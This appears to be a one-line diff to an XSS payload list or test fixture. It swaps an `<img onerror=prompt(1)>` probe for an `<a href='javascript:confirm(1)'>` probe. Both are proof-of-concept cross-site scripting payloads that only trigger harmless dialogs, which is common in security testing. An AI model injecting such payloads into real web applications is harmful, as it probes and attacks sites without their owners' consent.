@@ -1,1 +1,1 @@
-<img src=x onerror=prompt(1)>
+<a href="javascript:confirm(1)">
